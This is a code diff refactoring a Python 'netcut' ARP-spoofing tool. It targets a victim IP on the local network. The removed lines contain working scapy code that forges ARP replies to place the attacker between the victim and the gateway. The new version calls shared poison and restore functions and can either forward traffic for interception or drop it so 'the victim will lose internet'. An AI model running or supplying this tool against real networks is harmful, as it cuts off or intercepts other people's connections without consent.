@@ -1,56 +1,33 @@
+"""Standalone one-shot ARP poison, for quick experiments.
 
-"""ARP poisoning: make a victim and the gateway talk through us."""
+The real engine lives in ctl/cli; this is only a shortcut.
+usage: sudo .venv/bin/python -m netcut.spoof <victim-ip> [forward]
+"""
+
 from __future__ import annotations
-from .forward import Forwarding
 
 import ipaddress
 import signal
 import sys
 import time
 
-from scapy.all import ARP, Ether, sendp
-
+from .config import Entry
+from .ctl import poison, restore
+from .forward import Forwarding
 from .netinfo import discover
 from .scan import require_root, resolve_mac
 
 INTERVAL = 1.5
-RESTORE_ROUNDS = 5
-
-
-def spoof(net, dst_mac: str, dst_ip, claimed_ip) -> None:
-    """Tell dst_ip that claimed_ip lives at our MAC."""
-    frame = Ether(src=net.mac, dst=dst_mac) / ARP(
-        op=2,
-        hwsrc=net.mac,
-        psrc=str(claimed_ip),
-        hwdst=dst_mac,
-        pdst=str(dst_ip),
-    )
-    sendp(frame, iface=net.iface, verbose=False)
-
-
-def restore(net, dst_mac: str, dst_ip, claimed_ip, claimed_mac: str) -> None:
-    """Tell dst_ip the truth, a few times, so the cache heals."""
-    frame = Ether(src=claimed_mac, dst=dst_mac) / ARP(
-        op=2,
-        hwsrc=claimed_mac,
-        psrc=str(claimed_ip),
-        hwdst=dst_mac,
-        pdst=str(dst_ip),
-    )
-    for _ in range(RESTORE_ROUNDS):
-        sendp(frame, iface=net.iface, verbose=False)
-        time.sleep(0.2)
 
 
 def main() -> None:
     require_root()
     if len(sys.argv) not in (2, 3):
-        sys.exit("usage: sudo .venv/bin/python -m netcut.spoof <victim-ip> [forward]")
+        sys.exit(__doc__)
     forward = len(sys.argv) == 3
+
     net = discover()
     victim_ip = ipaddress.IPv4Address(sys.argv[1])
-
     victim_mac = resolve_mac(victim_ip, net.iface)
     if victim_mac is None:
         sys.exit(f"no ARP reply from {victim_ip} - is it awake and on this subnet?")
@@ -60,6 +37,7 @@ def main() -> None:
     if victim_mac == gw_mac:
         sys.exit("that is the gateway itself")
 
+    entry = Entry(ip=str(victim_ip), mac=victim_mac, mode="block")
     forwarding = Forwarding()
 
     print(f"victim  : {victim_ip} ({victim_mac})")
@@ -68,24 +46,22 @@ def main() -> None:
     print(f"forward : {'on' if forward else 'off (victim will lose internet)'}")
     print("poisoning - Ctrl-C to stop and restore\n")
 
-    def _stop(*_):
-        raise KeyboardInterrupt
-
-    signal.signal(signal.SIGTERM, _stop)
-
+    signal.signal(signal.SIGTERM, lambda *_: (_ for _ in ()).throw(KeyboardInterrupt))
     if forward:
         forwarding.enable()
 
     try:
         while True:
-            spoof(net, victim_mac, victim_ip, net.gateway)
-            spoof(net, gw_mac, net.gateway, victim_ip)
+            poison(net, entry, gw_mac)
             time.sleep(INTERVAL)
     except KeyboardInterrupt:
         print("\nrestoring...")
     finally:
-        restore(net, victim_mac, victim_ip, net.gateway, gw_mac)
-        restore(net, gw_mac, net.gateway, victim_ip, victim_mac)
+        restore(net, entry, gw_mac)
         if forward:
             forwarding.disable()
         print("done")
+
+
+if __name__ == "__main__":
+    main()
